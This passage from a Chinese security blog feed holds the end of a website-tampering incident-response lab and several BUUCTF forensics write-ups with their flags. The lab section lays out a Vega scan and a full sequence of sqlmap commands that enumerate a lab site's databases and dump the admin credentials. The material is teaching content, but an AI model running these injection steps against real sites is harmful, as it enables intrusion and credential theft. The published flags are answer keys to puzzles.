+<h3 id="5-对网站进行漏洞扫描">5. 对网站进行漏洞扫描</h3><p>（1）双击客户端的桌面【vega】图标</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-f6fc273d9a25.webp">
+    <img src="/images/emergency/em-f6fc273d9a25.webp"
+         alt="网站篡改应急响应：5. 对网站进行漏洞扫描 配图 59"
+         
+         loading="lazy" decoding="async" width="97" height="93"/>
+</a></p>
+<p>（2）点击左上角【start new Scan】按钮</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-23120d9d445b.webp">
+    <img src="/images/emergency/em-23120d9d445b.webp"
+         alt="网站篡改应急响应：5. 对网站进行漏洞扫描 配图 60"
+         
+         loading="lazy" decoding="async" width="438" height="196"/>
+</a></p>
+<p>（3）在URL输入框中输入www.any.com。点击【next】。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-d1b4133ce4f6.webp">
+    <img src="/images/emergency/em-d1b4133ce4f6.webp"
+         alt="网站篡改应急响应：5. 对网站进行漏洞扫描 配图 61"
+         
+         loading="lazy" decoding="async" width="593" height="671"/>
+</a></p>
+<p>（4）运行模块取消Response Processing Modles复选框，只对注入模块进行扫描，然后点击【finish】如图所示。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-774a60caf55a.webp">
+    <img src="/images/emergency/em-774a60caf55a.webp"
+         alt="64c8768918db3"
+         
+         loading="lazy" decoding="async" width="603" height="686"/>
+</a></p>
+<p>（5）由于扫描时间过长，本次实验只做SQL注入漏洞利用的演示，所以为了节省时间直至扫描出&quot;SQL Injection&quot;结果点击左上角的【Stop Scanner】按钮即可。（本次扫描需要等待10分钟左右，截图中的扫描结果仅供参考）</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-401f667dba61.webp">
+    <img src="/images/emergency/em-401f667dba61.webp"
+         alt="网站篡改应急响应：5. 对网站进行漏洞扫描 配图 63"
+         
+         loading="lazy" decoding="async" width="1073" height="603"/>
+</a></p>
+<p>（6） 单击【SQL injection】选项，如图所示，发现/down/index.php存在SQL注入漏洞。（截图中的扫描结果仅供参考，以实际为准）</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-9119aa396a7e.webp">
+    <img src="/images/emergency/em-9119aa396a7e.webp"
+         alt="网站篡改应急响应：5. 对网站进行漏洞扫描 配图 64"
+         
+         loading="lazy" decoding="async" width="1380" height="656"/>
+</a></p>
+<p>（7） 单击REQUEST参数，如图所示，发现存在注入的连接为“/down/index.php?page=1&amp;catid=0&amp;myord=dtime%200%200%20-%20-&amp;myshownums=&amp;showtj=&amp;author=&amp;key=”。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-d66e2a05eee7.webp">
+    <img src="/images/emergency/em-d66e2a05eee7.webp"
+         alt="网站篡改应急响应：5. 对网站进行漏洞扫描 配图 65"
+         
+         loading="lazy" decoding="async" width="1340" height="668"/>
+</a></p>
+<p>（8） 进入目录C:/sqlmap-master，打开cmd命令窗口，输入命令：python sqlmap.py -u “http://www.any.com/down/index.php?page=1&amp;catid=0&amp;myord=dtime%200%200%20-%20-&amp;myshownums=&amp;showtj=&amp;author=&amp;key=”，使用sqlmap进行探测，若出现[Y/N]选项可默认回车即可，如图所示。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-cf87737fc43c.webp">
+    <img src="/images/emergency/em-cf87737fc43c.webp"
+         alt="网站篡改应急响应：5. 对网站进行漏洞扫描 配图 66"
+         
+         loading="lazy" decoding="async" width="1279" height="595"/>
+</a></p>
+<p>（9）显示当前数据库是MySQL，中间件是Apache 2.2.16，程序语言为PHP，且在关键词myord处存在SQL注入。
+（10） 获取当前所有数据库信息，输入命令python sqlmap.py -u “http://www.any.com/down/index.php?page=1&amp;catid=0&amp;myord=dtime%200%200%20-%20-&amp;myshownums=&amp;showtj=&amp;author=&amp;key=” &ndash;dbs，如图所示。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-e6c45d1cbcd7.webp">
+    <img src="/images/emergency/em-e6c45d1cbcd7.webp"
+         alt="网站篡改应急响应：5. 对网站进行漏洞扫描 配图 67"
+         
+         loading="lazy" decoding="async" width="1279" height="597"/>
+</a></p>
+<p>显示当前共有information_schema、mysql、phpweb、test四个数据库。
+（11） 获取当前数据库信息，输入命令python sqlmap.py -u “http://www.any.com/down/index.php?page=1&amp;catid=0&amp;myord=dtime%200%200%20-%20-&amp;myshownums=&amp;showtj=&amp;author=&amp;key=” &ndash;current-db，如图所示。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-d2d987871477.webp">
+    <img src="/images/emergency/em-d2d987871477.webp"
+         alt="网站篡改应急响应：5. 对网站进行漏洞扫描 配图 68"
+         
+         loading="lazy" decoding="async" width="1277" height="596"/>
+</a></p>
+<p>显示当前数据库名为phpweb。
+（12） 列出当前数据库phpweb中所有的表，输入命令：python sqlmap.py -u “http://www.any.com/down/index.php?page=1&amp;catid=0&amp;myord=dtime%200%200%20-%20-&amp;myshownums=&amp;showtj=&amp;author=&amp;key=” -D phpweb &ndash;tables，如图所示。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-03ef04bbe9f4.webp">
+    <img src="/images/emergency/em-03ef04bbe9f4.webp"
+         alt="网站篡改应急响应：5. 对网站进行漏洞扫描 配图 69"
+         
+         loading="lazy" decoding="async" width="509" height="593"/>
+</a></p>
+<p>显示数据库phpweb中共有110个表，通过表的名词，判断在php_base_admin表中存放了管理员的相关信息。
+（13） 列出数据库phpweb中php_base_admin表中的所有字段，输入命令：python sqlmap.py -u “http://www.any.com/down/index.php?page=1&amp;catid=0&amp;myord=dtime%200%200%20-%20-&amp;myshownums=&amp;showtj=&amp;author=&amp;key=” -D phpweb -T php_base_admin &ndash;columns，如图所示。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-7d30f74c9508.webp">
+    <img src="/images/emergency/em-7d30f74c9508.webp"
+         alt="网站篡改应急响应：5. 对网站进行漏洞扫描 配图 70"
+         
+         loading="lazy" decoding="async" width="523" height="561"/>
+</a></p>
+<p>（14）显示在数据库phpweb的php_base_admin表中共有user、id、job、jobid、moveable、name、password共7个字段，判断user、name、password这三个字段中有管理员重要的信息内容。
+（15） 列出当前数据库phpweb中php_base_admin表中user、name、password字段中的内容，输入命令：python sqlmap.py -u “http://www.any.com/down/index.php?page=1&amp;catid=0&amp;myord=dtime%200%200%20-%20-&amp;myshownums=&amp;showtj=&amp;author=&amp;key=” -D phpweb -T php_base_admin -C user,name,password &ndash;dump，若出现[Y/N]或者其他提示默认回车即可，如图所示。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-4186ea13356a.webp">
+    <img src="/images/emergency/em-4186ea13356a.webp"
+         alt="网站篡改应急响应：5. 对网站进行漏洞扫描 配图 71"
+         
+         loading="lazy" decoding="async" width="1131" height="598"/>
+</a></p>
+<p>（16）显示管理员用户名为admin，密码为e10adc3949ba59abbe56e057f20f883e，此密码是经过MD5加密的密码，在括号中便是MD5解密后的密码即为：123456。</p>
+<h2 id="实验结果">【实验结果】</h2><ol>
+<li>判定网页已被篡改。</li>
+<li>完成系统及其日志排查。</li>
+<li>完成扫描网站漏洞并验证</li>
+</ol>
+<h2 id="实验思考">【实验思考】</h2><p>如何判断网页是否被篡改？</p>
+]]></content:encoded>
+    </item>
+    <item>
+      <title>BUUCTF [UTCTF2020]basic-forensics 1</title>
+      <link>https://yuexuan521.github.io/zh/posts/buuctf-utctf2020basic-forensics-1/</link>
+      <pubDate>Fri, 14 Mar 2025 15:51:54 +0000</pubDate>
+      <guid>https://yuexuan521.github.io/zh/posts/buuctf-utctf2020basic-forensics-1/</guid>
+      <description>BUUCTF [UTCTF2020]basic-forensics 1 Writeup：用 010Editor 查看打不开的 JPEG，发现文件实际包含电子书文本，搜索关键词后定位 flag。</description>
+      <content:encoded><![CDATA[<p><span class="post-figure-credited"><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-073f6c8f928d.webp">
+    <img src="/images/blog/blog-073f6c8f928d.webp"
+         alt="文章头图：蓝发少女插画，手写「刷题嘛~？」「一起听~」"
+         
+         loading="eager" decoding="async" fetchpriority="high" width="640" height="360"/>
+</a><span class="image-credit">
+    © YueXuan ·
+    <a href="https://creativecommons.org/licenses/by-nc-sa/4.0/deed.zh-hans" rel="license noreferrer" target="_blank">CC BY-NC-SA 4.0</a> ·
+    <a href="/zh/posts/buuctf-utctf2020basic-forensics-1/">原文</a>
+</span>
+</span></p>
+<p><strong>BUUCTF: <a href="https://buuoj.cn/challenges"target="_blank" rel="noopener noreferrer">https://buuoj.cn/challenges</a></strong></p>
+<hr>
+<p>相关阅读</p>
+<ul>
+<li><a href="https://ctf-wiki.org/"target="_blank" rel="noopener noreferrer">CTF Wiki</a></li>
+<li><a href="https://hello-ctf.com/"target="_blank" rel="noopener noreferrer">Hello CTF</a></li>
+<li><a href="https://ns.openctf.net/learn/"target="_blank" rel="noopener noreferrer">NewStar CTF</a></li>
+<li><a href="https://blog.csdn.net/qq_24033605/article/details/117336177"target="_blank" rel="noopener noreferrer">BUU-MISC-［UTCTF2020］basic-forensics</a></li>
+</ul>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-54cbf7e7568e.webp">
+    <img src="/images/blog/blog-54cbf7e7568e.webp"
+         alt="题目页「［UTCTF2020］basic-forensics 1」，附件 attachment.jpeg"
+         
+         loading="lazy" decoding="async" width="742" height="613"/>
+</a></p>
+<h2 id="题目描述">题目描述：</h2><p>得到的 flag 请包上 flag{} 提交。</p>
+<h3 id="密文">密文：</h3><p>下载附件，是一张打不开的图片</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-55330e1e633f.webp">
+    <img src="/images/blog/blog-55330e1e633f.webp"
+         alt="资源管理器里的 attachment.jpeg，大小 2,335 KB"
+         
+         loading="lazy" decoding="async" width="1026" height="46"/>
+</a></p>
+<hr>
+<h3 id="解题思路">解题思路：</h3><p>1、使用010Editor打开图片，发现似乎是一本书的数据</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-bad62f135e5c.webp">
+    <img src="/images/blog/blog-bad62f135e5c.webp"
+         alt="用 Notepad&#43;&#43; 打开这张 jpeg，内容竟是古腾堡电子书《堂吉诃德》的前言"
+         
+         loading="lazy" decoding="async" width="1009" height="874"/>
+</a></p>
+<p>直接搜索关键词“flag”，就找到flag了</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-e31b6f1a8b66.webp">
+    <img src="/images/blog/blog-e31b6f1a8b66.webp"
+         alt="第 2055 行找到 utflag{fil3_ext3nsi0ns_4r3nt_r34l}，底部查找结果列出 15 处 flag"
+         
+         loading="lazy" decoding="async" width="1489" height="1332"/>
+</a></p>
+<h3 id="flag">flag：</h3><div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">flag<span class="o">{</span>fil3_ext3nsi0ns_4r3nt_r34l<span class="o">}</span>
+</span></span></code></pre></td></tr></table>
+</div>
+</div><hr>
+<h2 id="-yuexuan-网络安全拓扑空间">🔒 YueXuan |网络安全拓扑空间</h2><h3 id="-攻防演化方程">🛡️ 攻防演化方程</h3><p><code>#CTF_TOP10% | #密码学 | #漏洞宇宙</code></p>
+<hr>
+<h3 id="-安全算法素因子分解">🔑 安全算法素因子分解</h3><p><strong>漏洞扫描定理</strong> ：</p>
+<p>$$
+\sqrt{61526} \approx 248 \quad \Rightarrow \quad \text{61,526次代码片分享构建248个攻防模型}
+$$</p>
+<p><strong>竞赛场博弈论</strong> ：</p>
+<p>$$
+\begin{cases} \text{CTF攻防矩阵} &amp; \nabla \cdot \vec{F} = \rho/\epsilon_0 \ \text{数模国赛优化解} &amp; \iint_{D} e^{x^2+y^2} , dx , dy \end{cases}
+$$</p>
+<hr>
+<h3 id="-云安全算子矩阵">🛰️ 云安全算子矩阵</h3><p>$$
+\text{专家算子} = \begin{bmatrix} \text{阿里云} &amp; \otimes &amp; \text{乘风者计划} \ \text{华为云} &amp; \oplus &amp; \text{云享专家} \ \end{bmatrix}^{\mathrm{T}}
+$$</p>
+<hr>
+<h3 id="-安全协议证明体系">🧩 安全协议证明体系</h3><p><strong>密码学引理</strong></p>
+<p>$$
+\mathbb{Z}_{p}^{*} \ni \alpha \xrightarrow{\text{ECDSA}} \sigma = (\gamma, \delta) \quad \Rightarrow \quad \text{云原生场景密钥演化}
+$$</p>
+<p><strong>威胁建模推论</strong></p>
+<p>$$
+\forall x \in \mathcal{V},\ \exists y \mid \mathop{\mathbb{P}}(X \leq \phi(y)) \geq 0.95 \quad \Rightarrow \quad \text{APT攻击概率收敛}
+$$</p>
+<hr>
+<h3 id="-尼采安全哲学">🌩️ 尼采安全哲学</h3><p>$$
+\mathop{\text{lim}}_{t\to\infty} \frac{\partial \Psi}{\partial t} = \lambda \Psi \quad \text{其中} \ \Psi = \text{&ldquo;深自缄默→声震人间&rdquo;}
+$$</p>
+<hr>
+<h3 id="-安全信道协议">📡 安全信道协议</h3><p>$$
+\begin{array}{ccc} \text{CTF Writeup库} &amp; \xleftrightarrow{\text{TLS1.3}} &amp; \text{漏洞星球} \ &amp; \Updownarrow &amp; \ \text{云安全智库} &amp; \xrightarrow{\text{AES-GCM}} &amp; \text{我的GitHub} \ \end{array}
+$$</p>
+<hr>
+<h4 id="-安全握手请求">🔗 安全握手请求</h4><p>$$
+\text{Let’s } \mathop{\text{Handshake}} \left( \frac{\text{你}}{\text{我}} \right) \ni { \text{知乎|GitHub|阿里云} }
+$$</p>
+]]></content:encoded>
+    </item>
+    <item>
+      <title>BUUCTF [GKCTF 2021]你知道apng吗 1</title>
+      <link>https://yuexuan521.github.io/zh/posts/buuctf-gkctf-2021%E4%BD%A0%E7%9F%A5%E9%81%93apng%E5%90%97-1/</link>
+      <pubDate>Sun, 19 Jan 2025 11:53:54 +0000</pubDate>
+      <guid>https://yuexuan521.github.io/zh/posts/buuctf-gkctf-2021%E4%BD%A0%E7%9F%A5%E9%81%93apng%E5%90%97-1/</guid>
+      <description>BUUCTF [GKCTF 2021]你知道apng吗 1 Writeup：使用PS（或在线PS）处理第一张图片，选择 编辑 – 变换 – 扭曲 ，此时扫码得到四分之一的flag。</description>
+      <content:encoded><![CDATA[<p><span class="post-figure-credited"><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-073f6c8f928d.webp">
+    <img src="/images/blog/blog-073f6c8f928d.webp"
+         alt="文章头图：蓝发少女插画，手写「刷题嘛~？」「一起听~」"
+         
+         loading="eager" decoding="async" fetchpriority="high" width="640" height="360"/>
+</a><span class="image-credit">
+    © YueXuan ·
+    <a href="https://creativecommons.org/licenses/by-nc-sa/4.0/deed.zh-hans" rel="license noreferrer" target="_blank">CC BY-NC-SA 4.0</a> ·
+    <a href="/zh/posts/buuctf-gkctf-2021%E4%BD%A0%E7%9F%A5%E9%81%93apng%E5%90%97-1/">原文</a>
+</span>
+</span></p>
+<p><strong>BUUCTF: <a href="https://buuoj.cn/challenges"target="_blank" rel="noopener noreferrer">https://buuoj.cn/challenges</a></strong></p>
+<hr>
+<p>相关阅读</p>
+<ul>
+<li><a href="https://ctf-wiki.org/"target="_blank" rel="noopener noreferrer">CTF Wiki</a></li>
+<li><a href="https://hello-ctf.com/"target="_blank" rel="noopener noreferrer">Hello CTF</a></li>
+<li><a href="https://ns.openctf.net/learn/"target="_blank" rel="noopener noreferrer">NewStar CTF</a></li>
+<li><a href="https://blog.csdn.net/weixin_45556441/article/details/119801433"target="_blank" rel="noopener noreferrer">buuctf ［GKCTF 2021］你知道apng吗 ＜apng图片格式的考察＞</a></li>
+<li><a href="https://blog.csdn.net/qq_29977871/article/details/128507643"target="_blank" rel="noopener noreferrer">buuctf-misc-［GKCTF 2021］你知道apng吗1</a></li>
+<li><a href="https://blog.csdn.net/wangjin7356/article/details/123402038"target="_blank" rel="noopener noreferrer">你知道apng吗</a></li>
+</ul>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-d26278227010.webp">
+    <img src="/images/blog/blog-d26278227010.webp"
+         alt="题目页「［GKCTF 2021］你知道apng吗 1」，附件 girl.apng"
+         
+         loading="lazy" decoding="async" width="743" height="616"/>
+</a></p>
+<h2 id="题目描述">题目描述：</h2><p>（flag由flag头包裹</p>
+<h2 id="密文">密文：</h2><p>下载附件，解压得到girl.apng文件。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-1a377986efa3.webp">
+    <img src="/images/blog/blog-1a377986efa3.webp"
+         alt="girl.apng，1,149 KB，显示为 APNG 文件"
+         
+         loading="lazy" decoding="async" width="1032" height="53"/>
+</a></p>
+<hr>
+<h2 id="解题思路">解题思路：</h2><p>1、根据题目 <code>你知道apng吗</code> ，搜索得到这是一种类似于GIF的动图文件。</p>
+<p><a href="https://www.bilibili.com/opus/301546385385594815"target="_blank" rel="noopener noreferrer">科普（APNG）</a></p>
+<blockquote>
+<p>APNG：我出身于PNG（便携式网络图形），我的使命就是淘汰GIF。我的全称是Animated Portable Network Graphics，我的本质是PNG的位图动画扩展，但未获PNG组织官方认可。我仍对原版PNG保持向下兼容，我的第1帧为标准PNG图像，剩余的动画和帧速等数据放在PNG扩展数据块，因此只支持原版PNG的软件会正确显示第1帧。Firefox与Chrome浏览器（59版本及以上）均可以直接打开我。</p>
+</blockquote>
+<p><a href="https://baike.baidu.com/item/APNG/3582613"target="_blank" rel="noopener noreferrer">APNG百度</a></p>
+<blockquote>
+<p>APNG（Animated Portable Network Graphics）是一个基于PNG（Portable Network Graphics）的位图动画格式，扩展方法类似主要用于网页的GIF 89a，仍对传统PNG保留向下兼容。第1帧是标准的单幅PNG图像，因此只支持原版PNG的软件能正常显示第1帧。剩余的动画帧和帧速数据储存在符合原版PNG标准的扩展数据块里。 APNG与Mozilla社区关系密切，格式标准文档就放在Mozilla网站。</p>
+</blockquote>
+<p>使用Firefox可以打开girl.apng，可以看到有多个二维码一闪而过。</p>
+<p>找到一个APNG在线查看工具： <a href="https://ezgif.com/split?err=expired"target="_blank" rel="noopener noreferrer">https://ezgif.com/split?err=expired</a> ，上传图片后，点击 <code>Split</code> ，得到每帧的图片。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-a14aeb66c71f.webp">
+    <img src="/images/blog/blog-a14aeb66c71f.webp"
+         alt="在线 GIF frame extractor，工具栏红框 split，底部「Split to frames!」"
+         
+         loading="lazy" decoding="async" width="1531" height="948"/>
+</a></p>
+<hr>
+<p><code>1、</code>
+<a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-7a030131434f.webp">
+    <img src="/images/blog/blog-7a030131434f.webp"
+         alt="其中一帧：女孩抱着花，右边浮出半张倾斜的二维码"
+         
+         loading="lazy" decoding="async" width="658" height="370"/>
+</a></p>
+<p><code>2、</code>
+<a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-fcebd7cf23b2.webp">
+    <img src="/images/blog/blog-fcebd7cf23b2.webp"
+         alt="另一帧：女孩起跳，背后隐约透出二维码"
+         
+         loading="lazy" decoding="async" width="658" height="370"/>
+</a></p>
+<p><code>3、</code>
+<a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-f44610eb3449.webp">
+    <img src="/images/blog/blog-f44610eb3449.webp"
+         alt="有一帧显示成「该图片可能违规或链接失效」"
+         
+         loading="lazy" decoding="async" width="1280" height="720"/>
+</a></p>
+<p><code>4、</code>
+<a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-f44610eb3449.webp">
+    <img src="/images/blog/blog-f44610eb3449.webp"
+         alt="紧接着还有一张同样的占位图"
+         
+         loading="lazy" decoding="async" width="1280" height="720"/>
+</a></p>
+<hr>
+<p>2、使用PS（或在线PS）处理第一张图片，选择 <code>编辑</code> –&gt; <code>变换</code> –&gt; <code>扭曲</code> ，此时扫码得到四分之一的flag。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-2df86d8cfedd.webp">
+    <img src="/images/blog/blog-2df86d8cfedd.webp"
+         alt="Photoshop 编辑 → 变换 → 扭曲，把斜着的二维码拉正"
+         
+         loading="lazy" decoding="async" width="1480" height="1339"/>
+</a></p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-14014979d773.webp">
+    <img src="/images/blog/blog-14014979d773.webp"
+         alt="QR Research 解出第一段 flag{a3c7e4e5"
+         
+         loading="lazy" decoding="async" width="808" height="987"/>
+</a></p>
+<p>第二张图片使用StegSolve，查看其它的通道，找到可以识别的二维码。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-77e5011fe7d0.webp">
+    <img src="/images/blog/blog-77e5011fe7d0.webp"
+         alt="StegSolve 切 Green plane 0，噪点里浮出一个小二维码"
+         
+         loading="lazy" decoding="async" width="994" height="727"/>
+</a></p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-5340815a1bbc.webp">
+    <img src="/images/blog/blog-5340815a1bbc.webp"
+         alt="解出 -9b9d"
+         
+         loading="lazy" decoding="async" width="808" height="987"/>
+</a></p>
+<p>剩下两张可以直接扫码得到四分之一flag，最后得到完整flag。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-9cb4ae263ccc.webp">
+    <img src="/images/blog/blog-9cb4ae263ccc.webp"
+         alt="另一帧原图里的二维码解出 -ad20，颜色反色且镜像"
+         
+         loading="lazy" decoding="async" width="808" height="987"/>
+</a></p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-1f84bebb7096.webp">
+    <img src="/images/blog/blog-1f84bebb7096.webp"
+         alt="最后一帧解出 -0327-288a235370ea}，四段拼起来才是完整 flag"
+         
+         loading="lazy" decoding="async" width="808" height="987"/>
+</a></p>
+<h2 id="flag">flag：</h2><div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">flag<span class="o">{</span>a3c7e4e5-9b9d-ad20-0327-288a235370ea<span class="o">}</span>
+</span></span></code></pre></td></tr></table>
+</div>
+</div>]]></content:encoded>
+    </item>
+    <item>
+      <title>BUUCTF [SUCTF2018]followme 1</title>
+      <link>https://yuexuan521.github.io/zh/posts/buuctf-suctf2018followme-1/</link>
+      <pubDate>Tue, 17 Dec 2024 09:00:00 +0000</pubDate>
+      <guid>https://yuexuan521.github.io/zh/posts/buuctf-suctf2018followme-1/</guid>
+      <description>BUUCTF [SUCTF2018]followme 1 Writeup：有两种方法，先讲讲我的解题经过。我首先简单浏览了一下流量，发现有大量HTTP流量，并且似乎存在爆破行为。过滤出HTTP流量，查看到爆破密码的步骤，随便看一个就捡到了flag。</description>
+      <content:encoded><![CDATA[<p><span class="post-figure-credited"><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-073f6c8f928d.webp">
+    <img src="/images/blog/blog-073f6c8f928d.webp"
+         alt="文章头图：蓝发少女插画，手写「刷题嘛~？」「一起听~」"
+         
+         loading="eager" decoding="async" fetchpriority="high" width="640" height="360"/>
+</a><span class="image-credit">
+    © YueXuan ·
+    <a href="https://creativecommons.org/licenses/by-nc-sa/4.0/deed.zh-hans" rel="license noreferrer" target="_blank">CC BY-NC-SA 4.0</a> ·
+    <a href="/zh/posts/buuctf-suctf2018followme-1/">原文</a>
+</span>
+</span></p>
+<p><strong>BUUCTF: <a href="https://buuoj.cn/challenges"target="_blank" rel="noopener noreferrer">https://buuoj.cn/challenges</a></strong></p>
+<hr>
+<p>相关阅读</p>
+<ul>
+<li><a href="https://ctf-wiki.org/"target="_blank" rel="noopener noreferrer">CTF Wiki</a></li>
+<li><a href="https://hello-ctf.com/"target="_blank" rel="noopener noreferrer">Hello CTF</a></li>
+<li><a href="https://ns.openctf.net/learn/"target="_blank" rel="noopener noreferrer">NewStar CTF</a></li>
+</ul>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-a4bc67bb673c.webp">
+    <img src="/images/blog/blog-a4bc67bb673c.webp"
+         alt="题目页「［SUCTF2018］followme 1」，附 GitHub 来源与 attachment.p…"
+         
+         loading="lazy" decoding="async" width="738" height="588"/>
+</a></p>
+<h2 id="题目描述">题目描述：</h2><p>得到的 flag 请包上 flag{} 提交。来源： <a href="https://github.com/hebtuerror404/CTF_competition_warehouse_2018"target="_blank" rel="noopener noreferrer">https://github.com/hebtuerror404/CTF_competition_warehouse_2018</a></p>
+<h2 id="密文">密文：</h2><p>下载附件得到attachment.pcapng文件</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-0f650439252a.webp">
+    <img src="/images/blog/blog-0f650439252a.webp"
+         alt="attachment.pcapng，17,838 KB，显示为 Wireshark capture"
+         
+         loading="lazy" decoding="async" width="1048" height="79"/>
+</a></p>
+<hr>
+<h2 id="解题思路">解题思路：</h2><p>1、有两种方法，先讲讲我的解题经过。我首先简单浏览了一下流量，发现有大量HTTP流量，并且似乎存在爆破行为。过滤出HTTP流量，查看到爆破密码的步骤，随便看一个就捡到了flag。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-4f5a61e326f3.webp">
+    <img src="/images/blog/blog-4f5a61e326f3.webp"
+         alt="Wireshark 过滤 http，多条 POST /build/index.php?action=login&amp;_=…，下方表单里 password 值在 ASCII 区红框标出 SUCTF{password_is_not_weak}"
+         
+         loading="lazy" decoding="async" width="1600" height="845"/>
+</a></p>
+<h3 id="方法一">方法一：</h3><p>使用Wireshark，在分组字节流中查找包含 <code>ctf</code> 的内容，可以找到flag</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-331db3942bd1.webp">
+    <img src="/images/blog/blog-331db3942bd1.webp"
+         alt="搜索框里输入 ctf，命中 100408 条，红框高亮 SUCTF{password_is_not_weak}"
+         
+         loading="lazy" decoding="async" width="1600" height="843"/>
+</a></p>
+<h3 id="方法二">方法二：</h3><p>将全部HTTP对象导出</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-080b2f7bbe72.webp">
+    <img src="/images/blog/blog-080b2f7bbe72.webp"
+         alt="文件 → 导出 → HTTP 对象列表，列出 robots.txt、jquery.js 等，红框是「Save All」"
+         
+         loading="lazy" decoding="async" width="1491" height="1081"/>
+</a></p>
+<p>发现大量的文件如下：</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-1ed88f3a7437.webp">
+    <img src="/images/blog/blog-1ed88f3a7437.webp"
+         alt="记事本打开 login%3f_=6975b9a9f7a359d322e…，内容是 name=admin&amp;password=asdasdasd&amp;referer=…"
+         
+         loading="lazy" decoding="async" width="1167" height="264"/>
+</a></p>
+<p>搜索文件中的关键词，使用grep命令，查找到flag</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">grep -r -i  <span class="s2">&#34;ctf&#34;</span>
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-77f023f710c2.webp">
+    <img src="/images/blog/blog-77f023f710c2.webp"
+         alt="kali 里 grep -r -i &ldquo;ctf&rdquo; 命中的结果，红框标出 SUCTF{password_is_not_weak}"
+         
+         loading="lazy" decoding="async" width="1600" height="134"/>
+</a></p>
+<h2 id="flag">flag：</h2><div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">SUCTF<span class="o">{</span>password_is_not_weak<span class="o">}</span>
+</span></span><span class="line"><span class="cl">flag<span class="o">{</span>password_is_not_weak<span class="o">}</span>
+</span></span></code></pre></td></tr></table>
+</div>
+</div>]]></content:encoded>
+    </item>
+    <item>
+      <title>BUUCTF [WUSTCTF2020]girlfriend 1</title>
+      <link>https://yuexuan521.github.io/zh/posts/buuctf-wustctf2020girlfriend-1/</link>
+      <pubDate>Mon, 18 Nov 2024 12:58:09 +0000</pubDate>
+      <guid>https://yuexuan521.github.io/zh/posts/buuctf-wustctf2020girlfriend-1/</guid>
+      <description>BUUCTF [WUSTCTF2020]girlfriend 1 Writeup：尝试听girlfriend.wav音频文件，刚开始没有听出是手机键盘拨号声。后面看题解，得知是DTMF拨号音识别。</description>
+      <content:encoded><![CDATA[<p><span class="post-figure-credited"><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-073f6c8f928d.webp">
+    <img src="/images/blog/blog-073f6c8f928d.webp"
+         alt="文章头图：蓝发少女插画，手写「刷题嘛~？」「一起听~」"
+         
+         loading="eager" decoding="async" fetchpriority="high" width="640" height="360"/>
+</a><span class="image-credit">
+    © YueXuan ·
+    <a href="https://creativecommons.org/licenses/by-nc-sa/4.0/deed.zh-hans" rel="license noreferrer" target="_blank">CC BY-NC-SA 4.0</a> ·
+    <a href="/zh/posts/buuctf-wustctf2020girlfriend-1/">原文</a>
+</span>
+</span></p>
